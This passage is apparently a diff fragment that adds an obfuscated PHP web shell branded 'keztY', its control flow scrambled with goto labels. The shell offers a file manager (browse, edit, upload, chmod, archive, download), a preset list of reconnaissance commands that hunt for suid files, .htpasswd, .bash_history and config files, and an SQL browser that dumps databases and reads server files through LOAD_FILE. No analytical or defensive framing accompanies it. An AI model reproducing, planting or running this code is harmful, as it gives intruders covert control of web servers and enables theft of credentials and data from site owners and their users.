+            echo "&nbsp;file name: <input type=text name=p2 value='keztY_" . date("Ymd_His") . "." . ($_COOKIE['act'] == 'zip' ? 'zip' : 'tar.gz') . "'>&nbsp;";
+        }
+        goto tdmpB;
+        TTIBo: if ($dirContent === false)  {
+            goto HJcHr;
+            IRiRo: return;
+            goto KFyPf;
+            GBr66: keztYFooter();
+            goto IRiRo;
+            HJcHr: echo 'Can\'t open this folder!';
+            goto GBr66;
+            KFyPf:
+        }
+        goto IMN57;
+        Sc3tp: for ($i = 0; $i < $n; $i++)  {
+            $ow = lufix_user(@fileowner($dirContent[$i]));
+            $gr = lufix_group(@filegroup($dirContent[$i]));
+            $tmp = array('name' => $dirContent[$i], 'path' => $GLOBALS['cwd'] . $dirContent[$i], 'modify' => date('Y-m-d H:i:s', @filemtime($GLOBALS['cwd'] . $dirContent[$i])), 'perms' => viewPermsColor($GLOBALS['cwd'] . $dirContent[$i]), 'size' => @filesize($GLOBALS['cwd'] . $dirContent[$i]), 'owner' => $ow['name'] ? $ow['name'] : @fileowner($dirContent[$i]), 'group' => $gr['name'] ? $gr['name'] : @filegroup($dirContent[$i]));
+            if (@is_file($GLOBALS['cwd'] . $dirContent[$i]))  {
+                $files[] = array_merge($tmp, array('type' => 'file'));
+            }  elseif (@is_link($GLOBALS['cwd'] . $dirContent[$i]))  {
+                $dirs[] = array_merge($tmp, array('type' => 'link', 'link' => readlink($tmp['path'])));
+            }  elseif (@is_dir($GLOBALS['cwd'] . $dirContent[$i]) && $dirContent[$i] != ".")  {
+                $dirs[] = array_merge($tmp, array('type' => 'dir'));
+            }
+        }
+        goto sBfKs;
+        jdTes: if (!empty($_COOKIE['f']))  {
+            $_COOKIE['f'] = @unserialize($_COOKIE['f']);
+        }
+        goto kopJs;
+        VL_WF: $dirContent = keztYScandir(isset($_POST['c']) ? $_POST['c'] : $GLOBALS['cwd']);
+        goto TTIBo;
+        IMN57: global $sort;
+        goto Eg91F;
+        DKeY6: keztYHeader();
+        goto pYnKj;
+        fCPlI: echo "<tr id=fak><td colspan=7>\r\n\t<input type=hidden name=ne value=''>\r\n\t<input type=hidden name=a value='FilesMan'>\r\n\t<input type=hidden name=c value='" . htmlspecialchars($GLOBALS['cwd']) . "'>\r\n\t<input type=hidden name=charset value='" . (isset($_POST['charset']) ? $_POST['charset'] : '') . "'><input type=hidden name=tkn value='" . $GLOBALS['auth_token'] . "'>\r\n\t<label><select name='p1'>";
+        goto m5_2t;
+        qfn2y: function cmp($a, $b)  {
+            if ($GLOBALS['sort'][0] != 'size')  {
+                return strcmp(strtolower($a[$GLOBALS['sort'][0]]), strtolower($b[$GLOBALS['sort'][0]])) * ($GLOBALS['sort'][1] ? 1 : -1);
+            }  else  {
+                return ($a['size'] < $b['size'] ? -1 : 1) * ($GLOBALS['sort'][1] ? 1 : -1);
+            }
+        }
+        goto FIelP;
+        FIelP: usort($files, "cmp");
+        goto LCzCA;
+        MsAxD: $files = array_merge($dirs, $files);
+        goto h0hqi;
+        KPy83: foreach ($files as $f)  {
+            echo '<tr' . ($l ? ' class=l1' : '') . '><td><input type=checkbox name="f[]" value="' . urlencode($f['name']) . '" class=chkbx></td><td><a href=# onclick="' . ($f['type'] == 'file' ? 'g(\'FilesTools\',null,\'' . urlencode($f['name']) . '\', \'view\')">' . htmlspecialchars($f['name']) : 'g(\'FilesMan\',\'' . $f['path'] . '\');" ' . (empty($f['link']) ? '' : "title='{$f['link']}'") . '><b>[ ' . htmlspecialchars($f['name']) . ' ]</b>') . '</a></td><td>' . ($f['type'] == 'file' ? viewSize($f['size']) : $f['type']) . '</td><td>' . $f['modify'] . '</td><td>' . $f['owner'] . '/' . $f['group'] . '</td><td><a href=# onclick="g(\'FilesTools\',null,\'' . urlencode($f['name']) . '\',\'chmod\')">' . $f['perms'] . '</td><td><a class="tooltip" data-tooltip="Rename" href="#" onclick="g(\'FilesTools\',null,\'' . urlencode($f['name']) . '\', \'rename\')">R</a> <a class="tooltip" data-tooltip="Touch" href="#" onclick="g(\'FilesTools\',null,\'' . urlencode($f['name']) . '\', \'touch\')">T</a>' . ($f['type'] == 'file' ? ' <a class="tooltip" data-tooltip="Frame" href="#" onclick="g(\'FilesTools\',null,\'' . urlencode($f['name']) . '\', \'frame\')">F</a> <a class="tooltip" data-tooltip="Edit" href="#" onclick="g(\'FilesTools\',null,\'' . urlencode($f['name']) . '\', \'edit\')">E</a> <a class="tooltip" data-tooltip="Download" href="#" onclick="g(\'FilesTools\',null,\'' . urlencode($f['name']) . '\', \'download\')">D</a>' : '') . '</td></tr>';
+            $l = $l ? 0 : 1;
+        }
+        goto fCPlI;
+        Eg91F: $sort = array('name', 1);
+        goto XvAGV;
+        b3gyp: echo "</select></label>";
+        goto cf8qt;
+        abo4L: if (class_exists('ZipArchive'))  {
+            echo "<option value='zip'>+ zip</option><option value='unzip'>- zip</option>";
+        }
+        goto GrHRE;
+        LCzCA: usort($dirs, "cmp");
+        goto MsAxD;
+        h0hqi: $l = 0;
+        goto KPy83;
+        NS751: $dirs = $files = array();
+        goto eTSff;
+        eTSff: $n = count($dirContent);
+        goto Sc3tp;
+        pYnKj: echo '<h1>File manager</h1><div class=content><script>p1_=p2_=p3_="";</script>';
+        goto VL_WF;
+        tdmpB: echo "<input type='submit' value='submit'></td></tr></form></table></div>";
+        goto ndyOX;
+        fFh96: echo "<script>\r\n\tfunction sa() {\r\n\t\tfor(i=0;i<d.files.elements.length;i++)\r\n\t\t\tif(d.files.elements[i].type == 'checkbox')\r\n\t\t\t\td.files.elements[i].checked = d.files.elements[0].checked;\r\n\t}\r\n</script>\r\n<table width='100%' class='main' cellspacing='0' cellpadding='2'>\r\n<form name=files method=post><tr><th width='13px'><input type=checkbox onclick='sa()' class=chkbx></th><th><a href='#' onclick='g(\"FilesMan\",null,\"s_name_" . ($sort[1] ? 0 : 1) . "\")'>Name</a></th><th><a href='#' onclick='g(\"FilesMan\",null,\"s_size_" . ($sort[1] ? 0 : 1) . "\")'>Size</a></th><th><a href='#' onclick='g(\"FilesMan\",null,\"s_modify_" . ($sort[1] ? 0 : 1) . "\")'>Modify</a></th><th>Owner/Group</th><th><a href='#' onclick='g(\"FilesMan\",null,\"s_perms_" . ($sort[1] ? 0 : 1) . "\")'>Permissions</a></th><th>Actions</th></tr>";
+        goto NS751;
+        kau8z: echo "<option value='copy'>Copy</option><option value='move'>Move</option><option value='delete'>Delete</option>";
+        goto abo4L;
+        ndyOX: keztYFooter();
+        goto JrcL0;
+        sBfKs: $GLOBALS['sort'] = $sort;
+        goto qfn2y;
+        m5_2t: if (!empty($_COOKIE['act']) && isset($_COOKIE['f']) && is_array($_COOKIE['f']))  {
+            echo "<option value='paste'>↳ Paste</option>";
+        }
+        goto kau8z;
+        GrHRE: echo "<option value='tar'>+ tar.gz</option>";
+        goto b3gyp;
+        XvAGV: if (!empty($_POST['p1']))  {
+            if (preg_match('!s_([A-z]+)_(\\d{1})!', $_POST['p1'], $match))  {
+                $sort = array($match[1], (int) $match[2]);
+            }
+        }
+        goto fFh96;
+        JrcL0:
+    }
+    goto a0a_l;
+    x4g0Q: function which($p)  {
+        goto mddDM;
+        WQAC5: return false;
+        goto IvQYE;
+        mddDM: $path = ex('which ' . $p);
+        goto fxwne;
+        fxwne: if (!empty($path))  {
+            return $path;
+        }
+        goto WQAC5;
+        IvQYE:
+    }
+    goto c2vjW;
+    VfV2X: if ($os == 'win')  {
+        $aliases = array("List Directory" => "dir", "Find index.php in current dir" => "dir /s /w /b index.php", "Find *config*.php in current dir" => "dir /s /w /b *config*.php", "Show active connections" => "netstat -an", "Show running services" => "net start", "User accounts" => "net user", "Show computers" => "net view", "ARP Table" => "arp -a", "IP Configuration" => "ipconfig /all");
+    }  else  {
+        $aliases = array("List dir" => "ls -lha", "list file attributes on a Linux second extended file system" => "lsattr -va", "show opened ports" => "netstat -an | grep -i listen", "process status" => "ps aux", "Find" => "", "find all suid files" => "find / -type f -perm -04000 -ls", "find suid files in current dir" => "find . -type f -perm -04000 -ls", "find all sgid files" => "find / -type f -perm -02000 -ls", "find sgid files in current dir" => "find . -type f -perm -02000 -ls", "find config.inc.php files" => "find / -type f -name config.inc.php", "find config* files" => "find / -type f -name \"config*\"", "find config* files in current dir" => "find . -type f -name \"config*\"", "find all writable folders and files" => "find / -perm -2 -ls", "find all writable folders and files in current dir" => "find . -perm -2 -ls", "find all service.pwd files" => "find / -type f -name service.pwd", "find service.pwd files in current dir" => "find . -type f -name service.pwd", "find all .htpasswd files" => "find / -type f -name .htpasswd", "find .htpasswd files in current dir" => "find . -type f -name .htpasswd", "find all .bash_history files" => "find / -type f -name .bash_history", "find .bash_history files in current dir" => "find . -type f -name .bash_history", "find all .fetchmailrc files" => "find / -type f -name .fetchmailrc", "find .fetchmailrc files in current dir" => "find . -type f -name .fetchmailrc", "Locate" => "", "locate httpd.conf files" => "locate httpd.conf", "locate vhosts.conf files" => "locate vhosts.conf", "locate proftpd.conf files" => "locate proftpd.conf", "locate psybnc.conf files" => "locate psybnc.conf", "locate my.conf files" => "locate my.conf", "locate admin.php files" => "locate admin.php", "locate cfg.php files" => "locate cfg.php", "locate conf.php files" => "locate conf.php", "locate config.dat files" => "locate config.dat", "locate config.php files" => "locate config.php", "locate config.inc files" => "locate config.inc", "locate config.inc.php" => "locate config.inc.php", "locate config.default.php files" => "locate config.default.php", "locate config* files " => "locate config", "locate .conf files" => "locate '.conf'", "locate .pwd files" => "locate '.pwd'", "locate .sql files" => "locate '.sql'", "locate .htpasswd files" => "locate '.htpasswd'", "locate .bash_history files" => "locate '.bash_history'", "locate .mysql_history files" => "locate '.mysql_history'", "locate .fetchmailrc files" => "locate '.fetchmailrc'", "locate backup files" => "locate backup", "locate dump files" => "locate dump", "locate priv files" => "locate priv");
+    }
+    goto HBuTR;
+    vv1BU: function keztYFooter()  {
+        $is_writable = is_writable($GLOBALS['cwd']) ? " <font color='#FFDB5F'>[ Writeable ]</font>" : " <font color=red>(Not writable)</font>";
+        echo "\r\n</div>\r\n<table class=info id=toolsTbl cellpadding=3 cellspacing=0 width=100%>\r\n\t<tr>\r\n\t\t<td><form onsubmit=\"" . (function_exists('actionFilesMan') ? "g(null,this.c.value,'');" : '') . "return false;\"><span>Change dir:</span><br><input class='toolsInp' type=text name=c value='" . htmlspecialchars($GLOBALS['cwd']) . "'><input type=submit value='submit'></form></td>\r\n\t\t<td><form onsubmit=\"" . (function_exists('actionFilesTools') ? "g('FilesTools',null,this.f.value);" : '') . "return false;\"><span>Read file:</span><br><input class='toolsInp' type=text name=f required><input type=submit value='submit'></form></td>\r\n\t</tr><tr>\r\n\t\t<td><form onsubmit=\"" . (function_exists('actionFilesMan') ? "g('FilesMan',null,'mkdir',this.d.value);" : '') . "return false;\"><span>Make dir:</span>{$is_writable}<br><input class='toolsInp' type=text name=d required><input type=submit value='submit'></form></td>\r\n\t\t<td><form onsubmit=\"" . (function_exists('actionFilesTools') ? "g('FilesTools',null,this.f.value,'mkfile');" : '') . "return false;\"><span>Make file:</span>{$is_writable}<br><input class='toolsInp' type=text name=f required><input type=submit value='submit'></form></td>\r\n\t</tr><tr>\r\n\t\t<td></td>\r\n\t\t<td><form method='post' " . (!function_exists('actionFilesMan') ? " onsubmit=\"return false;\" " : '') . "ENCTYPE='multipart/form-data'>\r\n\t\t<input type=hidden name=a value='FilesMan'>\r\n\t\t<input type=hidden name=c value='" . htmlspecialchars($GLOBALS['cwd']) . "'>\r\n\t\t<input type=hidden name=p1 value='uploadFile'>\r\n\t\t<input type=hidden name=ne value=''>\r\n\t\t<input type=hidden name=charset value='" . (isset($_POST['charset']) ? $_POST['charset'] : '') . "'><input type=hidden name=tkn value='" . $GLOBALS['auth_token'] . "'>\r\n\t\t<span>Upload file:</span>{$is_writable}<br><input class='toolsInp' type=file name=f[]  multiple><input type=submit value='submit'></form><br  ></td>\r\n\t</tr></table></div>\r\n\t<!-- particles --> <div id='particles-js'></div><script src='https://cdn.jsdelivr.net/particles.js/2.0.0/particles.min.js'></script>\r\n\t<script>particlesJS('particles-js', {'particles':{'number':{'value':80,'density':{'enable':true,'value_area':800}},'color':{'value':'#ffffff'},'shape':{'type':'triangle','stroke':{'width':0,'color':'#000000'},'polygon':{'nb_sides':5},'image':{'src':'img/github.svg','width':100,'height':100}},'opacity':{'value':0.5,'random':true,'anim':{'enable':false,'speed':1,'opacity_min':0.1,'sync':false}},'size':{'value':3,'random':true,'anim':{'enable':false,'speed':40,'size_min':0.1,'sync':false}},'line_linked':{'enable':true,'distance':200,'color':'#ffffff','opacity':0.4,'width':1},'move':{'enable':true,'speed':1,'direction':'none','random':true,'straight':false,'out_mode':'out','bounce':false,'attract':{'enable':false,'rotateX':10000,'rotateY':10000}}},'interactivity':{'detect_on':'canvas','events':{'onhover':{'enable':true,'mode':'grab'},'onclick':{'enable':true,'mode':'repulse'},'resize':true},'modes':{'grab':{'distance':200,'line_linked':{'opacity':0.5}},'bubble':{'particles_nb':2}}},'retina_detect':true});</script>\r\n\t</body></html>";
+    }
+    goto EB32Z;
+    ucHkK:
+    goto NUOPo;
+    HBuTR:
+    goto sCy3O;
+    vrAbK: $home_cwd = @getcwd();
+    goto gFUYy;
+    VqRgK: if (!function_exists("posix_getgrgid") && strpos((string) @$GLOBALS['disable_functions'], 'posix_getgrgid') === false)  {
+        function posix_getgrgid($p)  {
+            return false;
+        }
+    }
+    goto GjNW7;
+    NCs1R: $default_use_ajax = true;
+    goto m_lP7;
+    uZPqu: $safe_mode = @ini_get('safe_mode');
+    goto XmeaL;
+    p8FYx: function actionSql()  {
+        goto kkqFv;
+        g0KXz: keztYFooter();
+        goto ptGLU;
+        mX1dv: if (isset($_POST['sql_host']))  {
+            if ($db->connect($_POST['sql_host'], $_POST['sql_login'], $_POST['sql_pass'], $_POST['sql_base']))  {
+                goto HDQ0z;
+                IlGaA: echo '</select></label>';
+                goto olNfR;
+                HDQ0z: switch ($_POST['charset'])  {
+                    case "Windows-1251": $db->setCharset('cp1251');
+                    break;
+                    case "UTF-8": $db->setCharset('utf8');
+                    break;
+                    case "KOI8-R": $db->setCharset('koi8r');
+                    break;
+                    case "KOI8-U": $db->setCharset('koi8u');
+                    break;
+                    case "cp866": $db->setCharset('cp866');
+                    break;
+                }
+                goto PcCDn;
+                AiPD0: while ($item = $db->fetch())  {
+                    $value = reset($item);
+                    echo '<option value="' . htmlspecialchars($value) . '" ' . ($value == $_POST['sql_base'] ? 'selected' : '') . '>' . htmlspecialchars($value) . '</option>';
+                    echo '<option value="' . $value . '" ' . ($value == $_POST['sql_base'] ? 'selected' : '') . '>' . $value . '</option>';
+                }
+                goto IlGaA;
+                PcCDn: $db->listDbs();
+                goto n7R7z;
+                n7R7z: echo "<label><select name=sql_base><option value=''></option>";
+                goto AiPD0;
+                olNfR:
+            }  else  {
+                echo $tmp;
+            }
+        }  else  {
+            echo $tmp;
+        }
+        goto jfVIj;
+        sv4Rm: if (@$_POST['p2'] == 'download' && @$_POST['p1'] != 'select')  {
+            goto xbo71;
+            zilZm: switch ($_POST['charset'])  {
+                case "Windows-1251": $db->setCharset('cp1251');
+                break;
+                case "UTF-8": $db->setCharset('utf8');
+                break;
+                case "KOI8-R": $db->setCharset('koi8r');
+                break;
+                case "KOI8-U": $db->setCharset('koi8u');
+                break;
+                case "cp866": $db->setCharset('cp866');
+                break;
+            }
+            goto vUsGa;
+            vUsGa: if (empty($_POST['file']))  {
+                goto FhPfJ;
+                AAtmJ: header("Content-Type: text/plain");
+                goto tCnRU;
+                k26TM: header("Content-Disposition: attachment; filename=dump.sql");
+                goto AAtmJ;
+                tCnRU: foreach ($_POST['tbl'] as $v)  {
+                    $db->dump($v);
+                }
+                goto AZ9Hj;
+                AZ9Hj: exit;
+                goto r0VJv;
+                FhPfJ: ob_start("ob_gzhandler", 4096);
+                goto k26TM;
+                r0VJv:
+            }  elseif ($fp = @fopen($_POST['file'], 'w'))  {
+                goto OzB93;
+                HlhLZ: unset($_POST['p2']);
+                goto BQn8B;
+                OzB93: foreach ($_POST['tbl'] as $v)  {
+                    $db->dump($v, $fp);
+                }
+                goto RKJBQ;
+                RKJBQ: fclose($fp);
+                goto HlhLZ;
+                BQn8B:
+            }  else  {
+                die('<script>alert("Error! Can\'t open file");window.history.back(-1)</script>');
+            }
+            goto ybTQS;
+            MKp3a: $db->selectdb($_POST['sql_base']);
+            goto zilZm;
+            xbo71: $db->connect($_POST['sql_host'], $_POST['sql_login'], $_POST['sql_pass'], $_POST['sql_base']);
+            goto MKp3a;
+            ybTQS:
+        }
+        goto ttL1v;
+        lvYK3: echo ">PostgreSql</option></select></label></td>\r\n<td><input type=text name=sql_host value=\"" . (empty($_POST['sql_host']) ? 'localhost' : htmlspecialchars($_POST['sql_host'])) . "\"></td>\r\n<td><input type=text name=sql_login value=\"" . (empty($_POST['sql_login']) ? 'root' : htmlspecialchars($_POST['sql_login'])) . "\"></td>\r\n<td><input type=text name=sql_pass value=\"" . (empty($_POST['sql_pass']) ? '' : htmlspecialchars($_POST['sql_pass'])) . "\" required></td><td>";
+        goto lboio;
+        lboio: $tmp = "<input type=text name=sql_base value=''>";
+        goto mX1dv;
+        xfBjE: if (@$_POST['type'] == 'pgsql')  {
+            echo 'selected';
+        }
+        goto lvYK3;
+        v_zQd: echo ">MySql</option><option value='pgsql' ";
+        goto xfBjE;
+        yocF6: if (@$_POST['type'] == 'mysql')  {
+            echo 'selected';
+        }
+        goto v_zQd;
+        sZXTm: $db = new DbClass($_POST['type']);
+        goto sv4Rm;
+        kkqFv: class DbClass  {
+            public $type;
+            public $link;
+            public $res;
+
+            public function __construct($type)  {
+                $this->type = (strtolower((string) $type) === 'pgsql') ? 'pgsql' : 'mysql';
+            }
+
+            public function connect($host, $user, $pass, $dbname)  {
+                if ($this->type === 'mysql')  {
+                    if (!function_exists('mysqli_connect'))  {
+                        return false;
+                    }
+                    $port = 3306;
+                    $host = (string) $host;
+                    if (strpos($host, ':') !== false)  {
+                        list($host, $port) = explode(':', $host, 2);
+                    }
+                    mysqli_report(MYSQLI_REPORT_OFF);
+                    $this->link = @mysqli_connect($host, $user, $pass, ($dbname !== '') ? $dbname : null, (int) $port);
+                    if (!$this->link)  {
+                        return false;
+                    }
+                    if ($dbname !== '')  {
+                        @mysqli_select_db($this->link, $dbname);
+                    }
+                    return true;
+                }
+                if (!function_exists('pg_connect'))  {
+                    return false;
+                }
+                $parts = explode(':', (string) $host);
+                $pgHost = $parts[0];
+                $pgPort = (isset($parts[1]) && $parts[1] !== '') ? $parts[1] : 5432;
+                $this->link = @pg_connect("host={$pgHost} port={$pgPort} user={$user} password={$pass} dbname={$dbname}");
+                return (bool) $this->link;
+            }
+
+            public function selectdb($db)  {
+                if ($this->type === 'mysql')  {
+                    if (!$this->link)  {
+                        return false;
+                    }
+                    return (bool) @mysqli_select_db($this->link, $db);
+                }
+                return false;
+            }
+
+            public function query($str)  {
+                if (!$this->link)  {
+                    return $this->res = false;
+                }
+                if ($this->type === 'mysql')  {
+                    return $this->res = @mysqli_query($this->link, $str);
+                }
+                return $this->res = @pg_query($this->link, $str);
+            }
+
+            public function fetch($res = null)  {
+                if ($res === null)  {
+                    $res = $this->res;
+                }
+                if (!$res)  {
+                    return false;
+                }
+                if ($this->type === 'mysql')  {
+                    return @mysqli_fetch_assoc($res);
+                }
+                return @pg_fetch_assoc($res);
+            }
+
+            public function listDbs()  {
+                if ($this->type === 'mysql')  {
+                    return $this->query('SHOW DATABASES');
+                }
+                return $this->query("SELECT datname FROM pg_database WHERE datistemplate != 't'");
+            }
+
+            public function listTables()  {
+                if ($this->type === 'mysql')  {
+                    return $this->query('SHOW TABLES');
+                }
+                return $this->query("SELECT table_name FROM information_schema.tables WHERE table_schema != 'information_schema' AND table_schema != 'pg_catalog'");
+            }
+
+            public function error()  {
+                if ($this->type === 'mysql')  {
+                    return $this->link ? @mysqli_error($this->link) : '';
+                }
+                return $this->link ? @pg_last_error($this->link) : '';
+            }
+
+            public function setCharset($str)  {
+                if (!$this->link)  {
+                    return false;
+                }
+                if ($this->type === 'mysql')  {
+                    return @mysqli_set_charset($this->link, $str);
+                }
+                return @pg_set_client_encoding($this->link, $str);
+            }
+
+            public function loadFile($str)  {
+                if (!$this->link)  {
+                    return false;
+                }
+                if ($this->type === 'mysql')  {
+                    $q = "SELECT LOAD_FILE('" . @mysqli_real_escape_string($this->link, $str) . "') AS file";
+                    return $this->fetch($this->query($q));
+                }
+                $this->query("CREATE TEMP TABLE keztY2(file text)");
+                $this->query("COPY keztY2 FROM '" . addslashes($str) . "'");
+                $this->query('SELECT file FROM keztY2');
+                $r = array();
+                while ($i = $this->fetch())  {
+                    $r[] = $i['file'];
+                }
+                $this->query('DROP TABLE keztY2');
+                return array('file' => implode("\n", $r));
+            }
+
+            public function dump($table, $fp = false)  {
+                $emit = function ($s) use ($fp)  {
+                    if ($fp)  {
+                        fwrite($fp, $s);
+                    }  else  {
+                        echo $s;
+                    }
+                };
+                if ($this->type === 'mysql')  {
+                    $safe = str_replace('`', '``', $table);
+                    $res = $this->query('SHOW CREATE TABLE `' . $safe . '`');
+                    $create = $res ? @mysqli_fetch_array($res) : false;
+                    if (!$create)  {
+                        return false;
+                    }
+                    $emit($create[1] . ";\n");
+                    $this->query('SELECT * FROM `' . $safe . '`');
+                    $i = 0;
+                    $head = true;
+                    while ($item = $this->fetch())  {
+                        $sql = '';
+                        if ($i % 1000 == 0)  {
+                            $head = true;
+                            $sql = ";\n\n";
+                        }
+                        $columns = array();
+                        foreach ($item as $k => $v)  {
+                            if ($v === null)  {
+                                $item[$k] = 'NULL';
+                            }  elseif (is_int($v))  {
+                                $item[$k] = $v;
+                            }  else  {
+                                $item[$k] = "'" . @mysqli_real_escape_string($this->link, $v) . "'";
+                            }
+                            $columns[] = '`' . $k . '`';
+                        }
+                        if ($head)  {
+                            $sql .= 'INSERT INTO `' . $safe . '` (' . implode(', ', $columns) . ") VALUES \n\t(" . implode(', ', $item) . ')';
+                            $head = false;
+                        }  else  {
+                            $sql .= "\n\t,(" . implode(', ', $item) . ')';
+                        }
+                        $emit($sql);
+                        $i++;
+                    }
+                    if (!$head)  {
+                        $emit(";\n\n");
+                    }
+                    return true;
+                }
+                $this->query('SELECT * FROM ' . $table);
+                while ($item = $this->fetch())  {
+                    $columns = array();
+                    foreach ($item as $k => $v)  {
+                        $item[$k] = "'" . addslashes($v) . "'";
+                        $columns[] = $k;
+                    }
+                    $emit('INSERT INTO ' . $table . ' (' . implode(', ', $columns) . ') VALUES (' . implode(', ', $item) . ");\n");
+                }
+                return true;
+            }
+        }
+        goto sZXTm;
+        EA3jF: echo "\r\n<h1>Sql browser</h1><div class=content>\r\n<form name='sf' method='post' onsubmit='fs(this);'><table cellpadding='2' cellspacing='0'><tr>\r\n<td>Type</td><td>Host</td><td>Login</td><td>Password</td><td>Database</td><td></td></tr><tr>\r\n<input type=hidden name=ne value=''><input type=hidden name=a value=Sql><input type=hidden name=p1 value='query'><input type=hidden name=p2 value=''><input type=hidden name=c value='" . htmlspecialchars($GLOBALS['cwd']) . "'><input type=hidden name=charset value='" . (isset($_POST['charset']) ? $_POST['charset'] : '') . "'><input type=hidden name=tkn value='" . $GLOBALS['auth_token'] . "'>\r\n<td><label><select name='type'><option value='mysql' ";
+        goto yocF6;
+        d3uBH: echo '</div>';
+        goto g0KXz;
+        Hyz6A: if (isset($db) && $db->link)  {
+            goto TY1LM;
+            YsTD1: if (!empty($_POST['sql_base']))  {
+                goto DCFaf;
+                pHeJo: echo "<tr><td width=1 style='border-top:2px solid #666;'><span>Tables:</span><br><br>";
+                goto WKpjx;
+                APP6s: echo "</td></tr>";
+                goto FzMRr;
+                Vz78Q: echo "</textarea><br/><input type=submit value='Execute'>";
+                goto APP6s;
+                psA9b: echo "<input type='checkbox' onclick='is();'> <input type=submit value='Dump' onclick='document.sf.p2.value=\"download\";document.sf.submit();'><br>File path:<input type=text name=file value='dump.sql'></td><td style='border-top:2px solid #666;'>";
+                goto CfD4Z;
+                YMcUf: echo "<br></form><form onsubmit='d.sf.p1.value=\"query\";d.sf.p2.value=this.query.value;document.sf.submit();return false;'><textarea name='query' style='width:100%;height:100px'>";
+                goto WSvK5;
+                LyymD: if (@$_POST['p1'] == 'query' && !empty($_POST['p2']))  {
+                    $db->query(@$_POST['p2']);
+                    if ($db->res !== false)  {
+                        goto UNlVi;
+                        UNlVi: $title = false;
+                        goto Y72kd;
+                        QHK7K: $line = 1;
+                        goto uU69Y;
+                        Y72kd: echo '<table width=100% cellspacing=1 cellpadding=2 class=main>';
+                        goto QHK7K;
+                        uU69Y: while ($item = $db->fetch())  {
+                            if (!$title)  {
+                                goto ok3qO;
+                                L6UOu: $line = 2;
+                                goto Nl8zp;
+                                ok3qO: echo '<tr>';
+                                goto osn9u;
+                                FoJSC: reset($item);
+                                goto K82OE;
+                                osn9u: foreach ($item as $key => $value)  {
+                                    echo '<th>' . $key . '</th>';
+                                }
+                                goto FoJSC;
+                                V4RdS: echo '</tr><tr>';
+                                goto L6UOu;
+                                K82OE: $title = true;
+                                goto V4RdS;
+                                Nl8zp:
+                            }
+                            echo '<tr class="l' . $line . '">';
+                            $line = $line == 1 ? 2 : 1;
+                            foreach ($item as $key => $value)  {
+                                if ($value == null)  {
+                                    echo '<td><i>null</i></td>';
+                                }  else  {
+                                    echo '<td>' . nl2br(htmlspecialchars($value)) . '</td>';
+                                }
+                            }
+                            echo '</tr>';
+                        }
+                        goto HPJCI;
+                        HPJCI: echo '</table>';
+                        goto pgzhc;
+                        pgzhc:
+                    }  else  {
+                        echo '<div><b>Error:</b> ' . htmlspecialchars($db->error()) . '</div>';
+                    }
+                }
+                goto YMcUf;
+                WKpjx: $tbls_res = $db->listTables();
+                goto Tna9w;
+                CfD4Z: if (@$_POST['p1'] == 'select')  {
+                    goto TAhno;
+                    VUxB1: $db->query('SELECT COUNT(*) as n FROM ' . $_POST['p2']);
+                    goto MxhLD;
+                    IODBj: $_POST['p3']--;
+                    goto Yb3FV;
+                    HzxdH: $pages = ceil($num['n'] / 30);
+                    goto I_vOG;
+                    MxhLD: $num = $db->fetch();
+                    goto HzxdH;
+                    I_vOG: echo "<script>d.sf.onsubmit=function(){st(\"" . $_POST['p2'] . "\", d.sf.p3.value)}</script><span>" . $_POST['p2'] . "</span> ({$num['n']} records) Page # <input type=text name='p3' value=" . (int) $_POST['p3'] . ">";
+                    goto t8ojE;
+                    TAhno: $_POST['p1'] = 'query';
+                    goto sOclz;
+                    t8ojE: echo " of {$pages}";
+                    goto ZkVZq;
+                    LWyR4: if ($_POST['p3'] < $pages)  {
+                        echo " <a href=# onclick='st(\"" . $_POST['p2'] . '", ' . ($_POST['p3'] + 1) . ")'>Next &gt;</a>";
+                    }
+                    goto IODBj;
+                    sOclz: $_POST['p3'] = $_POST['p3'] ? $_POST['p3'] : 1;
+                    goto VUxB1;
+                    Yb3FV: if ($_POST['type'] == 'pgsql')  {
+                        $_POST['p2'] = 'SELECT * FROM ' . $_POST['p2'] . ' LIMIT 30 OFFSET ' . $_POST['p3'] * 30;
+                    }  else  {
+                        $_POST['p2'] = 'SELECT * FROM `' . $_POST['p2'] . '` LIMIT ' . $_POST['p3'] * 30 . ',30';
+                    }
+                    goto PwT2T;
+                    PwT2T: echo "<br><br>";
+                    goto q8QoW;
+                    ZkVZq: if ($_POST['p3'] > 1)  {
+                        echo " <a href=# onclick='st(\"" . $_POST['p2'] . '", ' . ($_POST['p3'] - 1) . ")'>&lt; Prev</a>";
+                    }
+                    goto LWyR4;
+                    q8QoW:
+                }
+                goto LyymD;
+                DCFaf: $db->selectdb($_POST['sql_base']);
+                goto pHeJo;
+                WSvK5: if (!empty($_POST['p2']) && $_POST['p1'] != 'loadfile')  {
+                    echo htmlspecialchars($_POST['p2']);
+                }
+                goto Vz78Q;
+                Tna9w: while ($item = $db->fetch($tbls_res))  {
+                    $value = reset($item);
+                    if (!empty($_POST['sql_count']))  {
+                        $n = $db->fetch($db->query('SELECT COUNT(*) as n FROM ' . $value . ''));
+                    }
+                    $value = htmlspecialchars($value);
+                    echo "<nobr><input type='checkbox' name='tbl[]' value='" . $value . "'>&nbsp;<a href=# onclick=\"st('" . $value . "',1)\">" . $value . "</a>" . (empty($_POST['sql_count']) ? '&nbsp;' : " <small>({$n['n']})</small>") . "</nobr><br>";
+                }
+                goto psA9b;
+                FzMRr:
+            }
+            goto BBlC3;
+            U2u_d: if ($_POST['type'] == 'mysql')  {
+                $db->query("SELECT 1 FROM mysql.user WHERE concat(`user`, '@', `host`) = USER() AND `File_priv` = 'y'");
+                if ($db->fetch())  {
+                    echo "<form onsubmit='d.sf.p1.value=\"loadfile\";document.sf.p2.value=this.f.value;document.sf.submit();return false;'><span>Load file</span> <input  class='toolsInp' type=text name=f><input type=submit value='submit'></form>";
+                }
+            }
+            goto jbr57;
+            TY1LM: echo "<br/><table width=100% cellpadding=2 cellspacing=0>";
+            goto YsTD1;
+            BBlC3: echo "</table></form><br/>";
+            goto U2u_d;
+            jbr57: if (@$_POST['p1'] == 'loadfile')  {
+                $file = $db->loadFile($_POST['p2']);
+                echo '<br/><pre class=ml1>' . htmlspecialchars($file['file']) . '</pre>';
+            }
+            goto XutTh;
+            XutTh:
+        }  else  {
+            echo htmlspecialchars($db->error());
+        }
+        goto d3uBH;
